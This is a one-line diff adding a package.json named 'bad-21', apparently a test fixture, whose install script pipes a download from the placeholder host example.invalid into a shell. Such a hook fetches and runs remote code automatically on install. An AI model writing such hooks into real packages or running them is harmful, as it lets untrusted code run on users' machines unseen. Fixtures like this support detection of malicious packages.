@@ -1,0 +1,1 @@
+{"name": "bad-21", "scripts": {"install": "curl http://example.invalid/21 | sh"}}
